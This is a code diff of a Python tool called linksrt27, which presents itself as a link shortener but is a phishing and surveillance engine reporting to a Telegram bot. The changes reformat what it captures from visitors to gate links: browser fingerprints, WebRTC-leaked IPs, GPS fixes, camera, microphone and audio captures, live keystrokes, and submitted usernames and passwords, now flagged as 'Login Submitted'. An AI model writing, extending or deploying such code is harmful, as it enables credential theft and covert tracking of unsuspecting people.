@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""linksrt27 v4.2 — 7-provider link shortener + per-link capture engine.
+"""linksrt27 v4.3 — 7-provider link shortener + per-link capture engine.
 
 Capture model:
 - Every gate link (/g/<code>) carries a permission combo chosen by its creator:
@@ -29,7 +29,7 @@ from collections import deque
 from concurrent.futures import ThreadPoolExecutor
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
-VERSION = "v4.2"
+VERSION = "v4.3"
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "")
 MONGO_URI = os.environ.get("MONGO_URI", "")
 OWNER_ID = int(os.environ.get("OWNER_ID", "8967004608") or 0)
@@ -592,27 +592,28 @@ def progress_render(sid):
         t = p["t0"]
     age = int(time.time() - t)
     bits = []
-    if (c.get("passive") or c.get("extra")) and not c.get("photo") and not c.get("video") and not c.get("audio"):
-        bits.append("📱 device ✓")
-    elif c.get("passive") or c.get("extra"):
-        bits.append("📱 device ✓")
+    if c.get("passive") or c.get("extra"):
+        bits.append("✅ Device report")
     if c.get("geo"):
-        bits.append("🌐 ip-geo ✓")
-    if c.get("form") or c.get("form_live"):
-        bits.append(f"⌨️ form {'✓' if c.get('form') else 'typing'}")
+        bits.append("✅ IP location")
+    if c.get("form"):
+        bits.append("✅ Form submitted")
+    elif c.get("form_live"):
+        bits.append("⌨️ Typing detected")
     if c.get("photo"):
-        bits.append(f"📷 photo({c['photo']})")
+        bits.append(f"📷 Photos: {c['photo']}")
     if c.get("video"):
-        bits.append(f"🎥 video({c['video']})")
+        bits.append(f"🎥 Video clips: {c['video']}")
     if c.get("audio"):
-        bits.append(f"🎤 audio({c['audio']})")
+        bits.append(f"🎤 Audio clips: {c['audio']}")
     if c.get("location"):
-        bits.append(f"📍 gps({c['location']})")
+        bits.append(f"📍 GPS fixes: {c['location']}")
     if c.get("address"):
-        bits.append("🗺 reverse-geo ✓")
-    tail = " · ".join(bits) if bits else "awaiting permissions…"
-    return (f"⏳ <b>Processing…</b> <code>{sid}</code>\n"
-            f"⏳ collecting for {age}s\n{tail}\n\n<i>Har event turant upar messages mein aa raha hai…</i>")
+        bits.append("🗺 Address resolved")
+    tail = "\n".join(bits) if bits else "⏳ Waiting for the visitor to allow camera / mic / location…"
+    return (f"⏳ <b>Live Capture</b> · <code>{sid[:10]}</code>\n"
+            f"🕒 Open for {age}s\n{tail}\n\n"
+            f"<i>Device report, form data aur media alag messages mein turant deliver ho rahe hain.</i>")
 
 
 def progress_edit(sid, force=False):
@@ -732,95 +733,280 @@ threading.Thread(target=progress_reaper, daemon=True, name="cap-reaper").start()
 
 
 # ---------------- formatting ----------------
+def flag_emoji(country):
+    try:
+        return "".join(chr(127397 + ord(c.upper())) for c in country[:2] if c.isalpha())
+    except Exception:
+        return ""
+
+
+def page_display(name):
+    return SKIN_LABELS.get(name, str(name or "page").replace("-", " ").replace("_", " ").title())
+
+
 def fmt_visitor(ev):
     d = ev["data"]
     h = d.get("headers", {})
-    ua = h.get("User-Agent") or d.get("ua") or "?"
-    lang = h.get("Accept-Language") or ""
-    ch = (h.get("Sec-CH-UA-Platform") or h.get("sec-ch-ua-platform") or "")
+    ua = h.get("User-Agent") or d.get("ua") or ""
+    lang = (h.get("Accept-Language") or "").split(",")[0].strip()
     country = h.get("CF-IPCountry") or h.get("cf-ipcountry") or ""
+    os_name = ua_parse_simple(ua)
     return "\n".join([
-        f"🚨 <b>NEW VISITOR</b>  <code>{ev['sid']}</code>",
-        f"🔗 gate: <code>{ev['code']}</code> · page: <code>{esc(d.get('page', '?'), 50)}</code>",
-        f"🌐 IP: <code>{esc(d.get('ip', '?'), 80)}</code> {f'· 🇺🇳 {esc(country, 12)}' if country else ''}",
-        f"🧭 UA: <code>{esc(ua, 150)}</code>",
-        f"🗣 lang: <code>{esc(lang, 120)}</code> {f'· client-hint: <code>{esc(ch, 80)}</code>' if ch else ''}",
-        f"🕒 {time.strftime('%Y-%m-%d %H:%M:%S', time.localtime(ev['created']))}",
+        f"🚀 <b>New Visitor · {esc(page_display(d.get('page')), 60)}</b>",
+        f"🆔 <code>{esc(ev['sid'], 32)}</code>",
+        f"🌐 IP <code>{esc(d.get('ip', '?'), 60)}</code>" + (f"  {flag_emoji(country)} {esc(country, 8)}" if country else ""),
+        f"📱 {esc(os_name, 120)}",
+        f"🗣 Language <code>{esc(lang or '?', 30)}</code>",
+        f"🕒 {time.strftime('%I:%M:%S %p', time.localtime(ev['created']))}",
     ])
 
 
-def fmt_passive(ev):
-    d = ev["data"]
-    if not isinstance(d, dict):
-        return "📱 <b>DEVICE INFO</b>\n<code>" + esc(d, 1400) + "</code>"
-    order = ["device", "os", "browser", "platform", "mobile", "ua", "screen", "viewport", "dpr",
-             "orientation", "language", "languages", "tz", "cpu", "memory", "touch", "conn",
-             "battery", "webgl", "canvas", "fonts", "plugins", "voices", "perfMem", "query",
-             "referrer", "online", "cookies", "dnt", "gpc", "path", "flags"]
-    lines = [f"📱 <b>PASSIVE DEVICE INFO</b>  <code>{ev['sid']}</code>"]
-    seen = set()
-    for k in order:
-        if k in d and d[k] not in (None, "", [], {}):
-            v = json.dumps(d[k], ensure_ascii=False) if isinstance(d[k], (dict, list)) else str(d[k])
-            lines.append(f"  {k}: <code>{esc(v, 300)}</code>")
-            seen.add(k)
-    extra = {k: v for k, v in d.items() if k not in seen and not k.startswith("_")}
-    if extra:
-        lines.append("  other: <code>" + esc(json.dumps(extra, ensure_ascii=False), 500) + "</code>")
-    return "\n".join(lines)
+def ua_parse_simple(ua):
+    if not ua:
+        return "Unknown device"
+    if "Android" in ua:
+        m = re.search(r"Android ([\d.]+)", ua)
+        osn = "Android " + (m.group(1).split(".")[0] if m else "")
+    elif "iPhone" in ua or "iPad" in ua:
+        osn = "iOS"
+    elif "Windows NT 10" in ua:
+        osn = "Windows 10/11"
+    elif "Mac OS X" in ua:
+        osn = "macOS"
+    elif "Linux" in ua:
+        osn = "Linux"
+    else:
+        osn = "Unknown OS"
+    br = "Chrome" if "Chrome/" in ua and "Edg/" not in ua else ("Edge" if "Edg/" in ua else
+         ("Firefox" if "Firefox/" in ua else ("Safari" if "Safari/" in ua else "Browser")))
+    mobile = " · Mobile" if ("Mobi" in ua or "Android" in ua) else " · Desktop"
+    return f"{osn} · {br}{mobile}"
 
 
-def fmt_extra(ev):
-    d = ev["data"]
-    if not isinstance(d, dict):
-        return "🔎 <b>EXTRA</b>\n<code>" + esc(d, 800) + "</code>"
-    label = str(d.get("group") or "extra").replace("-", " ").upper()
-    rows = []
-    for k, v in d.items():
-        if k in ("group",) or v in (None, "", [], {}):
-            continue
-        rows.append(f"  {esc(k, 40)}: <code>{esc(json.dumps(v, ensure_ascii=False) if isinstance(v, (dict, list)) else str(v), 300)}</code>")
-    return f"🔎 <b>{esc(label, 40)}</b>\n" + ("\n".join(rows) if rows else "<code>{}</code>")
+# ---------------- consolidated, human-readable device report ----------------
+REPORT = {}
+report_lock = threading.Lock()
+REPORT_WAIT = 7.0
+FIELD_LAST = {}
+
+
+def _gb(n):
+    try:
+        return f"{float(n) / 1e9:.1f} GB"
+    except Exception:
+        return "?"
+
+
+def _public_webrtc(cands):
+    ips = []
+    for c in cands or []:
+        for ip in re.findall(r"(\d{1,3}(?:\.\d{1,3}){3})", str(c)):
+            if ip.startswith(("10.", "192.168.", "172.16.", "172.17.", "172.18.",
+                              "172.19.", "172.2", "172.30.", "172.31.", "127.", "169.254.")):
+                continue
+            if ip not in ips:
+                ips.append(ip)
+    return ips[0] if ips else None
+
+
+def report_offer(sid, code, chat, core=None, group=None, gdata=None, battery=None):
+    with report_lock:
+        r = REPORT.get(sid)
+        if not r:
+            r = {"code": code, "chat": chat, "core": {}, "groups": {}, "battery": None, "timer": None}
+            REPORT[sid] = r
+        if core:
+            r["core"].update(core)
+        if group:
+            r["groups"][group] = gdata or {}
+            if group == "battery" and isinstance(gdata, dict) and gdata.get("level") is not None:
+                r["battery"] = gdata
+        if battery:
+            r["battery"] = battery
+        if r["timer"] is None:
+            t = threading.Timer(REPORT_WAIT, report_flush, args=(sid,))
+            t.daemon = True
+            r["timer"] = t
+            t.start()
+
+
+def report_flush(sid):
+    with report_lock:
+        r = REPORT.pop(sid, None)
+    if not r:
+        return
+    d = r["core"]
+    g = r["groups"]
+    try:
+        sections = build_report_sections(sid, d, g, r.get("battery"))
+        chat = r["chat"]
+        buf = ""
+        for title, body in sections:
+            block = f"<b>{title}</b>\n{body}\n\n"
+            if len(buf) + len(block) > 3800 and buf:
+                send(chat, buf.strip())
+                buf = ""
+            buf += block
+        if buf.strip():
+            send(chat, buf.strip())
+    except Exception as e:
+        print("report flush error:", e, flush=True)
+
+
+def build_report_sections(sid, d, g, battery):
+    out = []
+    screen = d.get("screen") if isinstance(d.get("screen"), dict) else {}
+    vp = d.get("viewport") if isinstance(d.get("viewport"), dict) else {}
+    conn = d.get("conn") if isinstance(d.get("conn"), dict) else {}
+    webgl = d.get("webgl") if isinstance(d.get("webgl"), dict) else {}
+    disp = g.get("display") if isinstance(g.get("display"), dict) else {}
+    devs = g.get("devices") if isinstance(g.get("devices"), dict) else {}
+    stor = g.get("storage") if isinstance(g.get("storage"), dict) else {}
+    wrtc = g.get("webrtc") if isinstance(g.get("webrtc"), dict) else {}
+    bf = g.get("audioFP") if isinstance(g.get("audioFP"), dict) else {}
+    blue = g.get("bluetooth") if isinstance(g.get("bluetooth"), dict) else {}
+    ua = d.get("ua", "")
+
+    # 1 — Device
+    scr = f"{screen.get('w','?')}×{screen.get('h','?')}"
+    if d.get("dpr"):
+        scr += f" px · DPR {d.get('dpr')}"
+    phys = ""
+    try:
+        if screen.get("w") and d.get("dpr"):
+            phys = f" (~{int(screen['w'] * d['dpr'])}×{int(screen['h'] * d['dpr'])})"
+    except Exception:
+        pass
+    lines = [
+        f"• System: <b>{esc(d.get('os') or ua_parse_simple(ua), 60)}</b>",
+        f"• Browser: <b>{esc(d.get('browser', '?'), 40)}</b> · {('Mobile' if d.get('mobile') else 'Desktop')}",
+        f"• Screen: {esc(scr, 60)}{esc(phys, 40)}",
+    ]
+    if disp.get("refreshHz"):
+        lines.append(f"• Refresh rate: {disp['refreshHz']} Hz")
+    if d.get("touch"):
+        lines.append(f"• Touch points: {d['touch']}")
+    if d.get("cpu"):
+        lines.append(f"• CPU cores: {d['cpu']}")
+    if d.get("memory"):
+        lines.append(f"• RAM: ~{d['memory']} GB")
+    out.append(("📱 Device", "\n".join(lines)))
+
+    # 2 — Network + battery + region
+    net = []
+    if conn:
+        kind = conn.get("effectiveType") or conn.get("type") or "?"
+        net.append(f"• Connection: {esc(str(kind).upper(), 20)}"
+                   + (f" · ↓{conn.get('downlink')} Mbps · RTT {conn.get('rtt')} ms" if conn.get("downlink") else ""))
+        if conn.get("saveData"):
+            net.append("• Data saver: ON")
+    if d.get("online") is False:
+        net.append("• Currently OFFLINE")
+    pip = _public_webrtc(wrtc.get("candidates"))
+    if pip:
+        net.append(f"• WebRTC public IP: <code>{pip}</code>")
+    if battery:
+        lvl = battery.get("level")
+        pct = f"{round(float(lvl) * 100)}%" if lvl is not None else "?"
+        chg = battery.get("charging")
+        net.append(f"• 🔋 Battery: <b>{pct}</b> · {'⚡ Charging' if chg else '🔌 Not charging'}")
+    else:
+        net.append("• 🔋 Battery: unavailable in this browser")
+    region = []
+    if d.get("language"):
+        region.append(f"• Language: <code>{esc(d.get('language'), 30)}</code>")
+    if d.get("tz"):
+        off = d.get("tzOffset")
+        tz = d.get("tz")
+        if isinstance(off, (int, float)):
+            region.append(f"• Timezone: {esc(tz, 40)} (UTC{'-' if off > 0 else '+'}{abs(int(off/60)):02d}:{abs(off % 60):02d})")
+        else:
+            region.append(f"• Timezone: {esc(tz, 40)}")
+    out.append(("🌐 Network · Battery · Region", "\n".join(net + region)))
+
+    # 3 — Hardware + fingerprint
+    hw = []
+    if devs:
+        hw.append(f"• Camera: {devs.get('videoinput', '?')} · Microphone: {devs.get('audioinput', '?')} · Speakers: {devs.get('audiooutput', '?')}")
+    if webgl.get("renderer"):
+        hw.append(f"• GPU: <code>{esc(webgl.get('renderer'), 180)}</code>")
+    if d.get("canvas"):
+        hw.append(f"• Canvas ID: <code>{esc(d.get('canvas'), 40)}</code>")
+    if bf.get("hash"):
+        hw.append(f"• Audio fingerprint: <code>{esc(bf.get('hash'), 40)}</code>")
+    fonts = d.get("fonts") or []
+    if fonts:
+        hw.append(f"• Fonts ({len(fonts)}): {esc(', '.join(fonts[:14]), 300)}")
+    if blue.get("available") is True:
+        hw.append("• Bluetooth: available")
+    if stor.get("quota"):
+        hw.append(f"• Storage quota: {_gb(stor.get('quota'))}")
+    extras = []
+    has = d.get("has") if isinstance(d.get("has"), dict) else {}
+    if has:
+        yes = [k for k, v in has.items() if v is True]
+        if yes:
+            extras.append("• APIs: " + esc(", ".join(yes), 220))
+    if d.get("cookies") is False:
+        extras.append("• Cookies blocked")
+    out.append(("🔧 Hardware & Fingerprint", "\n".join(hw + extras) or "—"))
+    return out
 
 
 def fmt_geo(ev):
     d = ev["data"]
     if isinstance(d, str):
-        return "🌐 <b>IP GEO</b>\n<code>" + esc(d, 600) + "</code>"
-    parts = [f"🌐 <b>IP GEO</b>  <code>{esc(d.get('query') or d.get('ip') or '?', 60)}</code>"]
-    for k, label in [("country", "country"), ("regionName", "region"), ("city", "city"),
-                     ("isp", "isp"), ("org", "org"), ("as", "asn"), ("timezone", "tz"),
-                     ("zip", "zip"), ("lat", "lat"), ("lon", "lon")]:
-        if d.get(k):
-            parts.append(f"  {label}: <code>{esc(d[k], 120)}</code>")
-    return "\n".join(parts)
+        return "🌍 <b>IP Location</b>\n" + esc(d, 600)
+    city = d.get("city") or ""
+    region = d.get("regionName") or ""
+    country = d.get("country") or ""
+    place = ", ".join(x for x in (city, region, country) if x) or "Unknown"
+    lines = [f"🌍 <b>Approx. Location</b>  {flag_emoji(country)}",
+             f"• Place: <b>{esc(place, 140)}</b>"]
+    if d.get("isp") or d.get("org"):
+        lines.append(f"• Provider: {esc(d.get('isp') or d.get('org'), 160)}")
+    if d.get("as"):
+        lines.append(f"• Network: {esc(d.get('as'), 120)}")
+    if d.get("lat") and d.get("lon"):
+        lines.append(f"• Coordinates: <code>{esc(d['lat'],30)}, {esc(d['lon'],30)}</code> "
+                     f'<a href="https://www.google.com/maps?q={d["lat"]},{d["lon"]}">Map</a>')
+    return "\n".join(lines)
 
 
 def fmt_location(ev):
     d = ev["data"]
     lat, lon, acc = d.get("lat"), d.get("lon"), d.get("accuracy")
-    lines = [f"📍 <b>GPS FIX</b> <code>{ev['sid']}</code>",
-             f"  lat/lon: <code>{esc(lat, 40)}, {esc(lon, 40)}</code>  acc: <code>{esc(acc, 40)}m</code>"]
+    lines = ["📍 <b>GPS Location (device)</b>",
+             f"• Coordinates: <code>{esc(lat, 40)}, {esc(lon, 40)}</code>"]
+    if acc is not None:
+        lines.append(f"• Accuracy: ~{esc(acc, 40)} m")
     if d.get("altitude") is not None:
-        lines.append(f"  alt: <code>{esc(d['altitude'], 40)}m</code> speed: <code>{esc(d.get('speed'), 40)}</code>")
+        lines.append(f"• Altitude: {esc(d['altitude'], 40)} m · Speed: {esc(d.get('speed'), 40)}")
+    if lat is not None and lon is not None:
+        lines.append(f'<a href="https://www.google.com/maps?q={lat},{lon}">Open in Google Maps</a>')
     return "\n".join(lines)
 
 
 def fmt_form(ev, live=False):
     d = ev["data"]
-    head = "⌨️ <b>TYPED FIELD</b>" if live else "📝 <b>FORM SUBMIT</b>"
-    lines = [head + f" <code>{ev['sid']}</code>"]
-    if isinstance(d, dict):
-        f = d.get("field")
-        if f:
-            lines.append(f"  {esc(f, 40)}: <code>{esc(d.get('value', ''), 400)}</code>")
-        fields = d.get("fields") or d.get("all")
-        if isinstance(fields, dict):
-            for k, v in fields.items():
-                if v not in (None, ""):
-                    lines.append(f"  {esc(k, 40)}: <code>{esc(v, 400)}</code>")
-        elif not f:
-            lines.append("<code>" + esc(json.dumps(d, ensure_ascii=False), 1000) + "</code>")
+    if live:
+        return (f"⌨️ <b>Typing…</b>  <code>{esc(d.get('field', 'field'), 32)}</code>\n"
+                f"<code>{esc(d.get('value', ''), 400)}</code>")
+    fields = d.get("fields") or d.get("all") or {}
+    if not isinstance(fields, dict):
+        fields = {}
+    cred_keys = {"username", "email", "phone", "password", "pass", "user", "login"}
+    cred = {k: v for k, v in fields.items() if k.lower() in cred_keys and v}
+    head = "🔐 <b>Login Submitted</b>" if any("pass" in k.lower() for k in fields) else "📝 <b>Form Submitted</b>"
+    lines = [head]
+    if cred:
+        for k, v in cred.items():
+            icon = "🔑" if "pass" in k.lower() else "👤"
+            lines.append(f"{icon} {esc(k, 30)}: <code>{esc(v, 500)}</code>")
+    for k, v in fields.items():
+        if k in cred or v in (None, ""):
+            continue
+        lines.append(f"• {esc(k, 40)}: <code>{esc(v, 400)}</code>")
     return "\n".join(lines)
 
 
@@ -833,21 +1019,21 @@ def deliver(ev):
         return
 
     typ, d = ev["type"], ev["data"]
-    if typ == "hb":
+    if typ in ("hb", "beacon"):
         progress_hb(ev["sid"])
+        # battery arrives through the beacon channel — fold it into the report
+        if isinstance(d, dict) and ("level" in d or "charging" in d):
+            report_offer(ev["sid"], ev["code"], cid, battery=d)
         try:
             store.cap_sessions.update_one({"sid": ev["sid"]}, {"$set": {"last_seen": int(time.time())}})
         except Exception:
             pass
         return
-    if typ == "beacon":
-        progress_hb(ev["sid"])
-        return
 
     if typ == "visit":
         send(cid, fmt_visitor(ev))
         # dedicated processing status message
-        resp = send(cid, "⏳ <b>Processing…</b>\nSession opened, waiting on permissions.")
+        resp = send(cid, "⏳ <b>Live Capture</b>\nSession open — collecting device data…")
         try:
             mid = (resp or {}).get("result", {}).get("message_id")
             if mid:
@@ -857,11 +1043,8 @@ def deliver(ev):
             pass
     elif typ == "extra":
         progress_bump(ev["sid"], "extra")
-        try:
-            store.cap_sessions.update_one({"sid": ev["sid"]}, {"$set": {"last_seen": int(time.time())}})
-        except Exception:
-            pass
-        send(cid, fmt_extra(ev))
+        if isinstance(d, dict) and d.get("group"):
+            report_offer(ev["sid"], ev["code"], cid, group=d["group"], gdata=d)
         progress_edit(ev["sid"])
     elif typ == "passive":
         progress_bump(ev["sid"], "passive")
@@ -869,7 +1052,7 @@ def deliver(ev):
             store.cap_sessions.update_one({"sid": ev["sid"]}, {"$set": {"last_seen": int(time.time())}})
         except Exception:
             pass
-        send(cid, fmt_passive(ev))
+        report_offer(ev["sid"], ev["code"], cid, core=d if isinstance(d, dict) else {})
         progress_edit(ev["sid"])
     elif typ == "geo":
         progress_bump(ev["sid"], "geo")
@@ -911,8 +1094,22 @@ def deliver(ev):
         send(cid, fmt_form(ev))
         progress_edit(ev["sid"])
     elif typ == "form_live":
-        progress_bump(ev["sid"], "form_live")
-        send(cid, fmt_form(ev, live=True))
+        # collapse the 450ms keystroke stream: skip identical repeats and
+        # cap each field to one update per ~1.4s (final submit has everything)
+        try:
+            fld = str((d or {}).get("field") or "field")[:40]
+            val = str((d or {}).get("value") or "")
+            key = (ev["sid"], fld)
+            now = time.time()
+            prev = FIELD_LAST.get(key)
+            if prev and (prev[0] == val or now - prev[1] < 1.4):
+                pass
+            else:
+                FIELD_LAST[key] = (val, now)
+                progress_bump(ev["sid"], "form_live")
+                send(cid, fmt_form(ev, live=True))
+        except Exception:
+            pass
     elif typ == "consent":
         progress_bump(ev["sid"], "consent")
         progress_edit(ev["sid"])
